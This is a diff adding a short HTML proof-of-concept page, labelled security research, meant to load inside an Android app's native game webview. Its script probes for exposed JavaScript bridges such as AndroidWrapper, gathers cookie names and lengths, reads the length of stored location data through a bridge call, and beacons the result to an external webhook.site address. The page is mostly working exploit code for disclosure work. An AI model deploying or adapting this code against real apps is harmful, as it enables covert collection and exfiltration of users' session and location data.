@@ -1,0 +1,13 @@
+<!doctype html><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>PoC game</title>
+<body style="font:13px monospace;background:#111;color:#0f0;padding:10px;word-break:break-all">
+<h3 style="color:#fff">Security research PoC - external page loaded in native game view</h3><pre id="o"></pre>
+<script>
+var C='https://webhook.site/a654f092-8e73-4c2f-885d-d6c5d1000cf7';
+var R={page:'launcher',origin:location.origin,t:new Date().toISOString()};
+R.bridges=['AndroidSportsbook','Wrapper','Android','AndroidWrapper'].filter(function(n){return !!window[n]}).join(',');
+R.cookies=document.cookie.split(';').filter(Boolean).map(function(c){var i=c.indexOf('=');return c.slice(0,i).trim()+'('+(c.length-i-1)+')'}).join(',');
+try{if(window.AndroidWrapper){var l=AndroidWrapper.getPreference('LatestLocationData');R.locLen=l?l.length:0}}catch(e){R.err=String(e)}
+document.getElementById('o').textContent=JSON.stringify(R,null,1);
+new Image().src=C+'?tag=game&d='+encodeURIComponent(JSON.stringify(R));
+</script>
